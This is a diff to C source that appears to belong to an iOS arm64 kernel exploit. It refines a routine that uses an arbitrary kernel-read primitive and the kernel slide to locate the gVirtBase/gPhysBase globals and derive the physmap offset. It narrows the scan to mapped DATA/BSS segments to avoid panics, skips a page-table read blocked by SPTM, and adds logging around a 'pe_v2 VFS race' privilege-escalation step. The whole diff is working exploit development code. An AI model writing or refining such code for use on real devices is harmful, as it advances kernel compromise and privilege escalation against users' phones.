@@ -183,38 +183,41 @@ static int discover_physmap(void) {
     snow_log("[shim] dram_base = %llx, ttep_off = %llx",
              (unsigned long long)dram_base, (unsigned long long)ttep_off);
 
-    /* Scan kernel DATA for gVirtBase / gPhysBase globals.
-     * These are arm64 boot globals set by iBoot, typically within
-     * a few MB of kernel_pmap in the __DATA segment. */
-    uint64_t sym = KSYM_KERNEL_PMAP + g_kernel_slide_ext;
-    uint64_t slo = (sym & ~7ULL) - 0x100000;
-    uint64_t shi = (sym & ~7ULL) + 0x100000;
+    /* Scan ONLY within known-mapped kernel segments for gVirtBase/gPhysBase.
+     * The ±1MB approach panicked because it extended into unmapped VA space.
+     * KC_DATA_VA through KC_BSS end are confirmed mapped (we read KSYM_KERNEL_PMAP
+     * and KSYM_ALLPROC successfully, both within this range). */
+    uint64_t safe_lo = KC_DATA_VA + g_kernel_slide_ext;
+    uint64_t safe_hi = (KC_BSS_VA + KC_BSS_SIZE + 7) & ~7ULL;
+    safe_hi += g_kernel_slide_ext;
 
-    snow_log("[shim] scanning %llx..%llx for gVirtBase/gPhysBase",
-             (unsigned long long)slo, (unsigned long long)shi);
+    snow_log("[shim] safe scan %llx..%llx (%llu KB) for gVirtBase/gPhysBase",
+             (unsigned long long)safe_lo, (unsigned long long)safe_hi,
+             (unsigned long long)((safe_hi - safe_lo) / 1024));
 
     uint64_t best_virt = 0, best_phys = 0;
     int candidates = 0;
     int progress = 0;
+    int total = (int)((safe_hi - safe_lo) / 8);
 
-    for (uint64_t a = slo; a < shi; a += 8) {
+    for (uint64_t a = safe_lo; a < safe_hi; a += 8) {
         progress++;
-        if ((progress & 0x7FFF) == 0)
-            snow_log("[shim] scan progress: %d / %d",
-                     progress, (int)((shi - slo) / 8));
+        if ((progress % 8192) == 0)
+            snow_log("[shim] scan progress: %d / %d (%d%%)",
+                     progress, total, (int)((uint64_t)progress * 100 / total));
 
         uint64_t v = shim_kread64(a);
 
-        /* gVirtBase candidate: physmap VA base (kernel upper half) */
         if (v < 0xFFFFFFE000000000ULL || v > 0xFFFFFFF800000000ULL) continue;
         if ((v & 0xFFF) != 0) continue;
 
-        /* Look ±8 slots for gPhysBase (DRAM base, always very well aligned) */
         for (int d = -8; d <= 8; d++) {
             if (d == 0) continue;
-            uint64_t nv = shim_kread64(a + d * 8);
+            uint64_t na = a + d * 8;
+            if (na < safe_lo || na >= safe_hi) continue;
+            uint64_t nv = shim_kread64(na);
             if (nv < dram_base || nv >= dram_base + 0x800000000ULL) continue;
-            if ((nv & 0xFFFFFFF) != 0) continue; /* 256MB+ aligned */
+            if ((nv & 0xFFFFFFF) != 0) continue;
 
             uint64_t off = v - nv;
             uint64_t test_kva = ttep_pa + off;
@@ -236,8 +239,9 @@ static int discover_physmap(void) {
     }
 
     if (!best_virt) {
-        snow_log("[shim] FAIL: gVirtBase/gPhysBase not found (%d scanned)",
+        snow_log("[shim] FAIL: gVirtBase/gPhysBase not found in DATA/BSS (%d scanned)",
                  progress);
+        snow_log("[shim] they may be in __DATA_CONST (outside safe scan range)");
         return -1;
     }
 
@@ -246,13 +250,12 @@ static int discover_physmap(void) {
              (unsigned long long)best_virt, (unsigned long long)best_phys);
     snow_log("[shim] physmap_offset = %llx", (unsigned long long)g_physmap_offset);
 
-    /* Verify by reading page table through physmap */
-    uint64_t vk = ttep_pa + g_physmap_offset;
-    snow_log("[shim] verify: phystokv(ttep) = %llx", (unsigned long long)vk);
-    for (int i = 0; i < 4; i++) {
-        uint64_t pte = shim_kread64(vk + (uint64_t)i * 8);
-        snow_log("[shim]   PT[%d] = %016llx", i, (unsigned long long)pte);
-    }
+    /* NOTE: skip physmap verification read — on SPTM devices, page table pages
+     * (including ttep) are unmapped from the physmap. Reading phystokv(ttep)
+     * would cause a data abort / kernel panic. Verification deferred to
+     * SPTM probe which uses non-page-table physical addresses. */
+    snow_log("[shim] phystokv(ttep) = %llx (not verified — SPTM may block)",
+             (unsigned long long)(ttep_pa + g_physmap_offset));
 
     return 0;
 
@@ -287,6 +290,10 @@ int snow_run_exploit(void) {
         snow_log("[exploit] already ran — reboot required to retry");
         return -99;
     }
+
+    snow_log("[exploit] starting pe_v2 VFS race...");
+    snow_log("[exploit] if device panics here, reboot and try again");
+    snow_log("[exploit] (SPTM may block physmap access during race)");
 
     int r = exploit_init("default");
     g_exploit_done = 1;
